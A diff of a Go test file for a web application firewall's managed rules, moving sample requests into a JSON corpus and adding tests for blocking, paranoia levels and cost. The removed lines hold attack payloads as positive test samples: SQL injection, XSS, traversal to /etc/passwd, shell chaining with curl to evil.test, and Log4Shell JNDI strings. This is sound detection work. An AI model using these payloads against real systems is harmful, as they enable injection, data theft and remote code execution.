@@ -1,125 +1,214 @@
 package managed
 
 import (
+	"bytes"
 	"encoding/json"
-	"net/url"
+	"os"
+	"strconv"
 	"strings"
+	"sync"
 	"testing"
 
 	"github.com/Praximations/cloudflare/internal/edgeconfig"
 	"github.com/Praximations/cloudflare/internal/policy"
 )
 
-// req is a sample request. Every field the managed rules read is known in
-// its environment, so a rule evaluates to true or false, never unknown.
-type req struct {
-	method  string
-	uri     string // path?query, as sent
-	ua      string
-	referer string
-	cookie  string
-	body    string
+// request is a corpus request (testdata/corpus.json): the URI is the raw
+// request target (path and query as sent).
+type request struct {
+	Method  string            `json:"method,omitempty"`
+	URI     string            `json:"uri"`
+	Headers map[string]string `json:"headers,omitempty"`
+	Body    string            `json:"body,omitempty"`
 }
 
-func (r req) env() policy.StaticEnv {
-	method := r.method
-	if method == "" {
-		method = "GET"
-	}
-	path, query, _ := strings.Cut(r.uri, "?")
-	env := policy.StaticEnv{
-		"http.method":       policy.StringValue(method),
-		"http.uri":          policy.StringValue(r.uri),
-		"http.path":         policy.StringValue(path),
-		"http.query":        policy.StringValue(query),
-		"http.user_agent":   policy.StringValue(r.ua),
-		"http.referer":      policy.StringValue(r.referer),
-		"http.cookie":       policy.StringValue(r.cookie),
-		"http.request.body": policy.StringValue(r.body),
-	}
-	args, _ := url.ParseQuery(query)
-	for _, k := range []string{"cmd", "exec"} { // the argument names the rules read
-		env[`http.request.args["`+k+`"]`] = policy.StringValue(args.Get(k))
-	}
-	return env
+func (r request) String() string {
+	b, _ := json.Marshal(r)
+	return string(b)
 }
 
-const browserUA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"
-
-// samples holds, per rule, a request it must match and a similar benign
-// request it must not.
-var samples = map[string]struct{ pos, neg req }{
-	"sqli-union-select":         {req{uri: "/item?id=1%20UNION%20ALL%20SELECT%20password%20FROM%20users"}, req{uri: "/news?q=labor+union+selects+leader"}},
-	"sqli-tautology":            {req{uri: "/item?id=1%27%20OR%20%271%27%3D%271"}, req{uri: "/books?author=O%27Reilly+or+others"}},
-	"sqli-time-based":           {req{uri: "/item?id=1+AND+SLEEP(5)"}, req{uri: "/blog?q=sleep+well"}},
-	"sqli-stacked-queries":      {req{uri: "/item?id=1;%20DROP%20TABLE%20users"}, req{uri: "/shop?q=drop+table+tennis"}},
-	"sqli-comment-evasion":      {req{uri: "/login?user=admin%27--"}, req{uri: "/q?text=it%27s+fine"}},
-	"sqli-catalog-access":       {req{uri: "/q?x=select+*+from+information_schema.tables"}, req{uri: "/q?x=schema+information"}},
-	"sqli-body":                 {req{method: "POST", uri: "/login", body: "user=a%27+or+1%3D1"}, req{method: "POST", uri: "/login", body: "user=alice&password=hunter2"}},
-	"sqli-keyword-pair":         {req{uri: "/q?x=select+name+from+t"}, req{uri: "/q?x=a+selection+of+fromage"}},
-	"xss-script-tag":            {req{uri: "/search?q=%3Cscript%3Ealert(1)%3C/script%3E"}, req{uri: "/blog/scripting-tips"}},
-	"xss-javascript-uri":        {req{uri: "/go?u=javascript:alert(1)"}, req{uri: "/docs/javascript:the-good-parts"}},
-	"xss-event-handler":         {req{uri: "/p?q=%3Cimg%20src=x%20onerror=alert(1)%3E"}, req{uri: "/products?sort=online"}},
-	"xss-iframe":                {req{uri: "/p?q=%3Ciframe%20src=//evil.test%3E"}, req{uri: "/frames/gallery"}},
-	"xss-svg-onload":            {req{uri: "/p?q=%3Csvg/onload=alert(1)%3E"}, req{uri: "/images/logo.svg"}},
-	"xss-body":                  {req{method: "POST", uri: "/comment", body: "text=%3Cscript%3Ealert(1)%3C/script%3E"}, req{method: "POST", uri: "/comment", body: `{"comment":"great post"}`}},
-	"traversal-dot-dot":         {req{uri: "/static/../../secret"}, req{uri: "/v1.2/docs/report..final.pdf"}},
-	"traversal-double-encoding": {req{uri: "/a/%252e%252e/b"}, req{uri: "/deals/25%25off"}},
-	"lfi-unix-files":            {req{uri: "/download?file=/etc/passwd"}, req{uri: "/blog/etc-tips"}},
-	"lfi-windows-files":         {req{uri: "/dl?f=C:%5CWindows%5Csystem32%5Ccmd.exe"}, req{uri: "/windows/update-guide"}},
-	"rce-command-substitution":  {req{uri: "/ping?ip=%24(whoami)"}, req{uri: "/cart?price=%2410"}},
-	"rce-shell-chaining":        {req{uri: "/ping?host=127.0.0.1;curl%20http://evil.test"}, req{uri: "/music?q=rock%20%26%26%20roll"}},
-	"rce-backticks":             {req{uri: "/q?x=%60id%60"}, req{uri: "/q?x=%60quoted%60"}},
-	"rce-webshell-args":         {req{uri: "/shell.php?cmd=whoami"}, req{uri: "/run?cmd=build"}},
-	"log4shell-jndi":            {req{uri: "/", ua: "${jndi:ldap://evil.test/a}"}, req{uri: "/", ua: browserUA}},
-	"log4shell-obfuscated":      {req{uri: "/", ua: "${${::-j}ndi:ldap://evil.test/a}"}, req{uri: "/", ua: "price ${amount}"}},
-	"sensitive-vcs":             {req{uri: "/.git/config"}, req{uri: "/github/readme"}},
-	"sensitive-dotfiles":        {req{uri: "/.env"}, req{uri: "/environment"}},
-	"sensitive-config-backup":   {req{uri: "/wp-config.php.bak"}, req{uri: "/wp-config.php"}},
-	"sensitive-dumps":           {req{uri: "/backup/db.sql"}, req{uri: "/sql-tutorial"}},
-	"scanner-user-agent":        {req{uri: "/", ua: "sqlmap/1.7.2#stable (https://sqlmap.org)"}, req{uri: "/", ua: browserUA}},
-	"protocol-trace-method":     {req{method: "TRACE", uri: "/"}, req{method: "GET", uri: "/"}},
-	"scanner-empty-user-agent":  {req{uri: "/", ua: ""}, req{uri: "/", ua: "curl/8.5.0"}},
+// corpus is testdata/corpus.json, shared with internal/conformance, which
+// runs the same requests through the edge.
+type corpus struct {
+	Comment string `json:"comment"`
+	Samples map[string]struct {
+		Match   []request `json:"match"`
+		NoMatch []request `json:"no_match"`
+	} `json:"samples"`
+	// Attacks must each be blocked at paranoia 1.
+	Attacks []request `json:"attacks"`
+	// Benign requests match no paranoia-1 rule.
+	Benign []request `json:"benign"`
 }
 
-// benign is a corpus of ordinary traffic no paranoia-1 rule may match.
-var benign = []req{
-	{uri: "/", ua: browserUA},
-	{uri: "/index.html", ua: browserUA, referer: "https://www.google.com/"},
-	{uri: "/favicon.ico", ua: browserUA},
-	{uri: "/static/app.min.js?v=3.2.1", ua: browserUA},
-	{uri: "/static/css/site.css", ua: browserUA},
-	{uri: "/images/logo.svg", ua: browserUA},
-	{uri: "/wp-content/uploads/2026/03/photo.jpg", ua: browserUA},
-	{uri: "/api/v1/users?page=2&per_page=50&sort=name", ua: "okhttp/4.12.0"},
-	{uri: "/api/v1/orders/12345", ua: "MyApp/2.3 (iPhone; iOS 18.1)"},
-	{uri: "/search?q=select+a+plan", ua: browserUA},
-	{uri: "/search?q=union+station+opening+hours", ua: browserUA},
-	{uri: "/search?q=O%27Reilly+books+on+SQL", ua: browserUA},
-	{uri: "/search?q=rock+%26+roll+hall+of+fame", ua: browserUA},
-	{uri: "/search?q=how+to+sleep+better", ua: browserUA},
-	{uri: "/search?q=drop+shipping+guide", ua: browserUA},
-	{uri: "/search?q=%22exact+phrase%22+-minus", ua: browserUA},
-	{uri: "/blog/2026/03/union-station-review", ua: browserUA},
-	{uri: "/docs/javascript-guide", ua: browserUA},
-	{uri: "/products/shoes?color=red&size=42", ua: browserUA, cookie: "session=abc123; theme=dark"},
-	{uri: "/cart?coupon=SAVE10&total=%2499.90", ua: browserUA},
-	{method: "POST", uri: "/login", ua: browserUA, body: "username=alice&password=correct+horse+battery"},
-	{method: "POST", uri: "/api/v1/comments", ua: browserUA, body: `{"text":"I don't think so, but it's fine.","rating":5}`},
-	{method: "POST", uri: "/graphql", ua: browserUA, body: `{"query":"{ user(id: 1) { name email } }"}`},
-	{method: "PUT", uri: "/api/v1/profile", ua: browserUA, body: `{"bio":"Select your favourite from the list"}`},
-	{method: "DELETE", uri: "/api/v1/sessions/current", ua: browserUA},
-	{method: "OPTIONS", uri: "/api/v1/users", ua: browserUA},
-	{method: "HEAD", uri: "/health", ua: "kube-probe/1.31"},
-	{uri: "/robots.txt", ua: "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"},
-	{uri: "/sitemap.xml", ua: "Mozilla/5.0 (compatible; bingbot/2.0)"},
-	{uri: "/download?file=report-2026.pdf", ua: browserUA},
-	{uri: "/redirect?to=https%3A%2F%2Fexample.com%2Fpath%3Fa%3D1", ua: browserUA},
-	{uri: "/feed.xml", ua: "Feedly/1.0", referer: "https://feedly.com/"},
-	{uri: "/calendar?from=2026-01-01&to=2026-12-31", ua: browserUA},
-	{uri: "/math?expr=1%2B1%3D2", ua: browserUA},
-	{uri: "/video/stream.m3u8", ua: "AppleCoreMedia/1.0.0"},
-	{uri: "/api/v1/items?filter=name%20eq%20%27Widget%27", ua: "python-requests/2.32.3"},
+var loadCorpus = sync.OnceValues(func() (*corpus, error) {
+	b, err := os.ReadFile("testdata/corpus.json")
+	if err != nil {
+		return nil, err
+	}
+	var c corpus
+	dec := json.NewDecoder(bytes.NewReader(b))
+	dec.DisallowUnknownFields()
+	if err := dec.Decode(&c); err != nil {
+		return nil, err
+	}
+	return &c, nil
+})
+
+func testCorpus(t *testing.T) *corpus {
+	t.Helper()
+	c, err := loadCorpus()
+	if err != nil {
+		t.Fatal(err)
+	}
+	return c
+}
+
+// env evaluates a request with the edge's field semantics
+// (internal/edge/security/env.go): http.uri is the raw target, http.path
+// the percent-decoded path with dot-segments resolved, http.query the raw
+// query, arguments are split on '&' and decoded with '+' as a space
+// (several values joined with ", "), headers are case-insensitive. Fields
+// no managed rule reads are unknown, so a test notices a new one.
+type env struct {
+	r              request
+	rawPath, query string
+}
+
+func newEnv(t *testing.T, r request) *env {
+	t.Helper()
+	path, query, _ := strings.Cut(r.URI, "?")
+	if ambiguousPath(path) {
+		t.Fatalf("%s: the edge answers 400 ambiguous_path before the WAF runs; put the payload in the query", r)
+	}
+	return &env{r: r, rawPath: path, query: query}
+}
+
+func (e *env) header(name string) string {
+	var vals []string
+	for k, v := range e.r.Headers {
+		if strings.EqualFold(k, name) {
+			vals = append(vals, v)
+		}
+	}
+	return strings.Join(vals, ", ")
+}
+
+func (e *env) Get(ref policy.FieldRef) policy.Value {
+	switch ref.Name {
+	case "http.method":
+		if e.r.Method == "" {
+			return policy.StringValue("GET")
+		}
+		return policy.StringValue(e.r.Method)
+	case "http.uri":
+		if e.query != "" {
+			return policy.StringValue(e.rawPath + "?" + e.query)
+		}
+		return policy.StringValue(e.rawPath)
+	case "http.path":
+		return policy.StringValue(removeDotSegments(unescape(e.rawPath, false)))
+	case "http.query":
+		return policy.StringValue(e.query)
+	case "http.user_agent":
+		return policy.StringValue(e.header("User-Agent"))
+	case "http.referer":
+		return policy.StringValue(e.header("Referer"))
+	case "http.cookie":
+		return policy.StringValue(e.header("Cookie"))
+	case "http.request.headers":
+		return policy.StringValue(e.header(ref.Key))
+	case "http.request.args":
+		var vals []string
+		for _, part := range strings.Split(e.query, "&") {
+			if part == "" {
+				continue
+			}
+			name, val, _ := strings.Cut(part, "=")
+			if unescape(name, true) == ref.Key {
+				vals = append(vals, unescape(val, true))
+			}
+		}
+		return policy.StringValue(strings.Join(vals, ", "))
+	case "http.request.body":
+		return policy.StringValue(e.r.Body)
+	}
+	return policy.UnknownValue(ref.Field.Type)
+}
+
+// unescape decodes %XX escapes, keeping a '%' not followed by two hex
+// digits; with plus, '+' is a space (as the edge's lenient decoding).
+func unescape(s string, plus bool) string {
+	var b strings.Builder
+	for i := 0; i < len(s); i++ {
+		switch c := s[i]; {
+		case c == '+' && plus:
+			b.WriteByte(' ')
+		case c == '%' && i+2 < len(s) && isHex(s[i+1]) && isHex(s[i+2]):
+			v, _ := strconv.ParseUint(s[i+1:i+3], 16, 8)
+			b.WriteByte(byte(v))
+			i += 2
+		default:
+			b.WriteByte(c)
+		}
+	}
+	return b.String()
+}
+
+func isHex(c byte) bool {
+	return c >= '0' && c <= '9' || c >= 'a' && c <= 'f' || c >= 'A' && c <= 'F'
+}
+
+// removeDotSegments resolves "." and ".." segments (as the edge does for
+// http.path; requests that have them never reach the WAF).
+func removeDotSegments(p string) string {
+	if !strings.Contains(p, "/.") {
+		return p
+	}
+	segs := strings.Split(p[1:], "/")
+	out := make([]string, 0, len(segs))
+	for i, s := range segs {
+		last := i == len(segs)-1
+		switch s {
+		case ".":
+			if last {
+				out = append(out, "")
+			}
+		case "..":
+			if len(out) > 0 {
+				out = out[:len(out)-1]
+			}
+			if last {
+				out = append(out, "")
+			}
+		default:
+			out = append(out, s)
+		}
+	}
+	return "/" + strings.Join(out, "/")
+}
+
+// ambiguousPath mirrors the edge ingress check (internal/edge/proxy):
+// paths with ';', backslashes, encoded slashes or dot-segments are answered
+// 400 before any rule runs.
+func ambiguousPath(p string) bool {
+	if p == "" || p[0] != '/' {
+		return false
+	}
+	if strings.ContainsAny(p, ";\\") {
+		return true
+	}
+	lp := strings.ToLower(p)
+	if strings.Contains(lp, "%2f") || strings.Contains(lp, "%5c") {
+		return true
+	}
+	for _, seg := range strings.Split(p[1:], "/") {
+		switch strings.ReplaceAll(strings.ReplaceAll(seg, "%2e", "."), "%2E", ".") {
+		case ".", "..":
+			return true
+		}
+	}
+	return false
 }
 
 func core(t *testing.T) edgeconfig.ManagedRuleset {
@@ -131,17 +220,32 @@ func core(t *testing.T) edgeconfig.ManagedRuleset {
 	return rs
 }
 
-func eval(t *testing.T, r edgeconfig.ManagedRule, q req) policy.Tri {
+func eval(t *testing.T, r edgeconfig.ManagedRule, q request) policy.Tri {
 	t.Helper()
 	prog, err := policy.Compile(r.Expression, policy.Options{})
 	if err != nil {
 		t.Fatalf("rule %s: %v", r.ID, err)
 	}
-	res, err := prog.EvalTri(q.env(), nil, nil)
+	res, err := prog.EvalTri(newEnv(t, q), nil, nil)
 	if err != nil {
 		t.Fatalf("rule %s: %v", r.ID, err)
 	}
+	if res == policy.Unknown {
+		t.Fatalf("rule %s on %s: unknown (the test env must know every field the rules read)", r.ID, q)
+	}
 	return res
+}
+
+// matching returns the rules of rs at most at paranoia level that match q.
+func matching(t *testing.T, rs edgeconfig.ManagedRuleset, level int, q request) []edgeconfig.ManagedRule {
+	t.Helper()
+	var out []edgeconfig.ManagedRule
+	for _, r := range rs.Rules {
+		if r.Paranoia <= level && eval(t, r, q) == policy.True {
+			out = append(out, r)
+		}
+	}
+	return out
 }
 
 func TestCoreLoads(t *testing.T) {
@@ -150,7 +254,7 @@ func TestCoreLoads(t *testing.T) {
 		t.Fatalf("got %s %s", rs.ID, rs.Version)
 	}
 	if n := len(rs.Rules); n < 25 || n > 64 {
-		t.Errorf("%d rules; want about 25", n)
+		t.Errorf("%d rules; want 25 to 64", n)
 	}
 	var progs []*policy.Program
 	for _, r := range rs.Rules {
@@ -163,6 +267,11 @@ func TestCoreLoads(t *testing.T) {
 		}
 		if len(prog.Lists()) != 0 {
 			t.Errorf("rule %s references lists %v", r.ID, prog.Lists())
+		}
+		for _, f := range prog.Fields() {
+			if strings.HasPrefix(f, "auth.") || strings.HasPrefix(f, "tls.client.") || strings.HasPrefix(f, "bot.") {
+				t.Errorf("rule %s reads %s; managed rules must not depend on zone access or bot signals", r.ID, f)
+			}
 		}
 		progs = append(progs, prog)
 	}
@@ -195,19 +304,25 @@ func TestCoreLoads(t *testing.T) {
 	}
 }
 
+// Every rule has samples it must match and similar requests it must not.
 func TestRuleSamples(t *testing.T) {
 	rs := core(t)
+	c := testCorpus(t)
 	for _, r := range rs.Rules {
 		t.Run(r.ID, func(t *testing.T) {
-			s, ok := samples[r.ID]
-			if !ok {
-				t.Fatalf("no positive/negative sample for rule %s", r.ID)
+			s, ok := c.Samples[r.ID]
+			if !ok || len(s.Match) == 0 || len(s.NoMatch) == 0 {
+				t.Fatalf("no positive and negative samples for rule %s", r.ID)
 			}
-			if got := eval(t, r, s.pos); got != policy.True {
-				t.Errorf("positive sample %+v: %v, want true", s.pos, got)
+			for _, q := range s.Match {
+				if got := eval(t, r, q); got != policy.True {
+					t.Errorf("sample %s: %v, want true", q, got)
+				}
 			}
-			if got := eval(t, r, s.neg); got != policy.False {
-				t.Errorf("negative sample %+v: %v, want false", s.neg, got)
+			for _, q := range s.NoMatch {
+				if got := eval(t, r, q); got != policy.False {
+					t.Errorf("negative sample %s: %v, want false", q, got)
+				}
 			}
 		})
 	}
@@ -215,29 +330,108 @@ func TestRuleSamples(t *testing.T) {
 	for _, r := range rs.Rules {
 		ids[r.ID] = true
 	}
-	for id := range samples {
+	for id := range c.Samples {
 		if !ids[id] {
-			t.Errorf("sample for unknown rule %s", id)
+			t.Errorf("samples for unknown rule %s", id)
 		}
 	}
 }
 
+// No paranoia-1 rule (the default level, which blocks) matches ordinary
+// traffic, including requests a review found blocked by earlier versions.
 func TestBenignCorpus(t *testing.T) {
-	if len(benign) < 30 {
-		t.Fatalf("benign corpus has %d requests; want at least 30", len(benign))
+	rs := core(t)
+	c := testCorpus(t)
+	if len(c.Benign) < 50 {
+		t.Fatalf("benign corpus has %d requests; want at least 50", len(c.Benign))
 	}
-	for _, r := range core(t).Rules {
-		for _, q := range benign {
-			got := eval(t, r, q)
-			switch {
-			case got == policy.Unknown:
-				t.Errorf("rule %s on %+v: unknown (the sample env must know every field)", r.ID, q)
+	for _, q := range c.Benign {
+		for _, r := range rs.Rules {
+			switch got := eval(t, r, q); {
 			case got == policy.True && r.Paranoia == 1:
-				t.Errorf("paranoia-1 rule %s matches benign request %s %s (ua %q, body %q)", r.ID, q.method, q.uri, q.ua, q.body)
-			case got == policy.True:
-				t.Logf("paranoia-%d rule %s matches benign request %s %s", r.Paranoia, r.ID, q.method, q.uri)
+				t.Errorf("paranoia-1 rule %s matches benign request %s", r.ID, q)
+			case got == policy.True && r.Paranoia == 2:
+				t.Logf("paranoia-2 rule %s matches benign request %s", r.ID, q)
 			}
 		}
+	}
+}
+
+// Paranoia 1 blocks common SQL injection, command injection, XSS and
+// Log4Shell payloads, including in bodies, cookies and headers.
+func TestAttackCorpus(t *testing.T) {
+	rs := core(t)
+	c := testCorpus(t)
+	for _, q := range c.Attacks {
+		blocked := false
+		for _, r := range matching(t, rs, 1, q) {
+			blocked = blocked || r.Action == policy.ActionBlock
+		}
+		if !blocked {
+			t.Errorf("attack %s is not blocked at paranoia 1", q)
+		}
+	}
+}
+
+// Every paranoia level adds rules: 1-3 block, 4 logs.
+func TestParanoiaLevels(t *testing.T) {
+	count := map[int]int{}
+	blocks := map[int]int{}
+	for _, r := range core(t).Rules {
+		count[r.Paranoia]++
+		if r.Action == policy.ActionBlock {
+			blocks[r.Paranoia]++
+		}
+	}
+	for level := 1; level <= MaxParanoia; level++ {
+		if count[level] < 4 {
+			t.Errorf("paranoia %d has %d rules; want at least 4", level, count[level])
+		}
+		if level < MaxParanoia && blocks[level] < 4 {
+			t.Errorf("paranoia %d has %d blocking rules; want at least 4", level, blocks[level])
+		}
+	}
+}
+
+// maxManagedCost bounds what the managed rules may add to the
+// firewall_managed phase at the highest paranoia level, so that tenant
+// rules keep most of policy.MaxPhaseCost.
+const maxManagedCost = policy.MaxPhaseCost * 15 / 100
+
+func TestExecutedCost(t *testing.T) {
+	rs := core(t)
+	prev := 0
+	for level := 1; level <= MaxParanoia; level++ {
+		cost, ok, err := ExecutedCost(CoreID, level, nil)
+		if err != nil || !ok {
+			t.Fatalf("ExecutedCost(%d) = %v, %v", level, ok, err)
+		}
+		t.Logf("paranoia %d: executed cost %d (%.1f%% of the phase limit)", level, cost, 100*float64(cost)/policy.MaxPhaseCost)
+		if cost <= prev {
+			t.Errorf("paranoia %d costs %d, not more than paranoia %d (%d)", level, cost, level-1, prev)
+		}
+		prev = cost
+	}
+	if prev > maxManagedCost {
+		t.Errorf("the managed rules cost %d at paranoia %d; keep them under %d", prev, MaxParanoia, maxManagedCost)
+	}
+	if c, _, _ := ExecutedCost(CoreID, 0, nil); c == 0 {
+		t.Error("paranoia 0 must run the paranoia-1 rules")
+	}
+	var ids []string
+	for _, r := range rs.Rules {
+		ids = append(ids, r.ID)
+	}
+	if c, _, _ := ExecutedCost(CoreID, MaxParanoia, ids); c != 0 {
+		t.Errorf("all rules disabled: cost %d", c)
+	}
+	full, _, _ := ExecutedCost(CoreID, 1, nil)
+	one, _, _ := ExecutedCost(CoreID, 1, []string{CoreID + ":" + rs.Rules[0].ID})
+	if one >= full {
+		t.Errorf("disabling %s: cost %d, want less than %d", rs.Rules[0].ID, one, full)
+	}
+	if _, ok, err := ExecutedCost("nope", 1, nil); ok || err != nil {
+		t.Errorf("unknown ruleset: %v, %v", ok, err)
 	}
 }
 
